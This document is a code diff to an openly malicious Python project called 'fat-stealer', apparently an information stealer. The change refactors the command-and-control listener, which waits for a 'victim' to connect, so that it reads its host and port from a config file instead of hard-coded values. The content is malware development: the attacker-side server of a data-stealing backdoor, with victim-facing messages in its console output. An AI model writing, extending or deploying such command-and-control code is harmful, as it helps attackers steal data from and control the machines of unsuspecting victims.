@@ -13,16 +13,16 @@ Designed following Clean Code principles:
 from __future__ import annotations
 
 import socket
-import sys
 
-HOST = "127.0.0.1"
-PORT = 8080
+from malware.config import load_config
+
 BACKLOG = 1
 
-BANNER = """
-[+] fat-stealer server running on {host}:{port}
-[+] Waiting for victim to connect...
-""".format(host=HOST, port=PORT)
+
+def resolve_endpoint() -> tuple[str, int]:
+    """Read the C2 endpoint from config.json (defaults if missing)."""
+    config = load_config()
+    return config.backdoor_host, config.backdoor_port
 
 
 def accept_connections() -> None:
@@ -34,13 +34,16 @@ def accept_connections() -> None:
     The server runs until KeyboardInterrupt (Ctrl+C).
     On exit, the socket is properly closed.
     """
+    host, port = resolve_endpoint()
+
     server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
 
     try:
-        server.bind((HOST, PORT))
+        server.bind((host, port))
         server.listen(BACKLOG)
-        print(BANNER)
+        print(f"\n[+] fat-stealer server running on {host}:{port}")
+        print("[+] Waiting for victim to connect...")
 
         while True:
             print("\nWaiting for incoming connection...")
